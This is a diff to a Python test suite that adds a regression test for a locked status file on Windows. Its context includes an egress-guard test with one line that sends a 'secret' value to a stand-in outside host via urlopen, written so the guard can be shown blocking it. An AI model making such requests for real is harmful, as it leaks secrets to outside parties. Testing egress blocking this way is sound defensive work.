@@ -224,3 +224,13 @@ def test_egress_guard_blocks_unlisted_hosts():
             urllib.request.urlopen("http://collect.example.net/x?k=secret", timeout=2)
     finally:
         egress.uninstall()
+
+
+def test_locked_status_file_does_not_stop_the_run(env, monkeypatch):
+    """Windows regression: `watch` holding status.json open made os.replace fail and crashed the run."""
+    import os as _os
+    paths, policy = env
+    put(paths, "a.txt", "Supplier: Larkfield Broadband\nTotal due £28.00\nPay by 4 Dec 2026.")
+    monkeypatch.setattr(_os, "replace", lambda *a, **k: (_ for _ in ()).throw(PermissionError("locked")))
+    r = run(paths, policy, TODAY, False, quiet=True)
+    assert not r["halted"] and r["results"][0]["status"] == "auto_done"
